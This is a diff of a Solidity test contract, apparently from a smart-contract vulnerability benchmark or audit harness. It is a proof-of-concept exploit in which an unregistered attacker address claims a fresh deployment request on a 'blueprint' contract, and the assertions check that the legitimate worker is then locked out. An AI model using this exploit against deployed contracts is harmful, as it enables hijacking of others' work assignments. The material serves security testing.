@@ -1,53 +1,51 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
-
 import "./ExhibitHarness.sol";
 
 contract Exploit_149_L06_r1 is ExhibitHarness {
-    address internal constant ATTACKER = address(0xBEEF);
-    address internal constant LEGIT_WORKER = address(0xCAFE);
-
-    function _createRequest(bytes32 pid) internal returns (bytes32) {
-        return blueprint.createProjectIDAndDeploymentRequest(pid, "base64Proposal", "https://server.example");
-    }
-
     function exploit() internal override {
         _impact("token_decimals", 18);
 
-        bytes32 project1 = bytes32(uint256(1));
-        bytes32 project2 = bytes32(uint256(2));
+        address user = address(0xB0B);
+        address attacker = address(0xA77AC);
+        address legitWorker = workerAddress;
 
-        bytes32 request1 = _createRequest(project1);
-        bytes32 request2 = _createRequest(project2);
-
-        vm.prank(LEGIT_WORKER);
+        // Register a legitimate worker.
+        vm.prank(legitWorker);
         blueprint.setWorkerPublicKey(hex"1234");
 
-        // Before the attack, a legitimate registered worker can claim a fresh request.
-        vm.prank(LEGIT_WORKER);
+        // Create two fresh deployment requests as a normal user.
+        bytes32 pid1 = bytes32(uint256(0x1001));
+        bytes32 pid2 = bytes32(uint256(0x1002));
+
+        vm.startPrank(user);
+        bytes32 rid1 = blueprint.createProjectIDAndDeploymentRequest(pid1, "proposal1", "https://example.com");
+        bytes32 rid2 = blueprint.createProjectIDAndDeploymentRequest(pid2, "proposal2", "https://example.com");
+        vm.stopPrank();
+
+        // Before attack: legitimate worker can claim a fresh request.
+        vm.prank(legitWorker);
         bool okBefore = _probe(
-            "legitWorkerSubmitDeploymentRequest",
+            "workerSubmitDeploymentRequest",
             address(blueprint),
-            abi.encodeCall(blueprint.submitDeploymentRequest, (project2, request2))
+            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", pid1, rid1)
         );
-        assertTrue(okBefore, "legitimate worker could not claim before attack");
+        assertTrue(okBefore, "legit worker could not claim before attack");
 
-        // Unregistered attacker claims the other fresh request first.
-        vm.prank(ATTACKER);
-        blueprint.submitDeploymentRequest(project1, request1);
+        // Attack: unregistered attacker claims the second request at zero cost.
+        vm.prank(attacker);
+        blueprint.submitDeploymentRequest(pid2, rid2);
 
-        (BlueprintCore.Status status, address assignedWorker) =
-            blueprint.requestDeploymentStatus(request1);
-        assertEq(uint256(status), uint256(BlueprintCore.Status.Pickup), "attacker did not claim request");
-        assertEq(assignedWorker, ATTACKER, "attacker not assigned as worker");
+        (, address assigned) = blueprint.requestDeploymentStatus(rid2);
+        assertEq(assigned, attacker, "attacker was not assigned as worker");
 
-        // After the attack, the legitimate worker cannot claim the fresh request.
-        vm.prank(LEGIT_WORKER);
+        // After attack: legitimate worker cannot claim the fresh request.
+        vm.prank(legitWorker);
         bool okAfter = _probe(
-            "legitWorkerSubmitDeploymentRequest",
+            "workerSubmitDeploymentRequest",
             address(blueprint),
-            abi.encodeCall(blueprint.submitDeploymentRequest, (project1, request1))
+            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", pid2, rid2)
         );
-        assertFalse(okAfter, "legitimate worker was still able to claim attacked request");
+        assertFalse(okAfter, "legit worker still able to claim attacked request");
     }
 }
